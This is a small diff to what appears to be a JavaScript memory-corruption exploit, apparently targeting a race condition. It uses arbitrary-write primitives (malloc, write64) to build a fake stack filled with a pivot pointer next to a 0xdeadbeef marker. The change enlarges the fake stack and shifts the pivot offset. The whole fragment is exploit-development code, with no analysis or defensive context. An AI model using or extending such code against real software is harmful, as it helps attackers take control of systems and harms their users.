@@ -888,10 +888,10 @@ var AGGR_PROBES = {
     A.write64(tsw + 8, 0);
     var name = A.malloc(32);
     A.write_string(name, 'raceobj');
-    var STACK = 0x1000;
+    var STACK = 0x2000;
     var stack = A.malloc(STACK);
     A.zero(stack, STACK);
-    var L = stack + STACK - 0x80;
+    var L = stack + STACK - 0x200;
     for (var j = 0; j < STACK; j += 8) A.write64(stack + j, L);
     var marker = A.malloc(8);
     A.write64(marker, 0xdeadbeef);
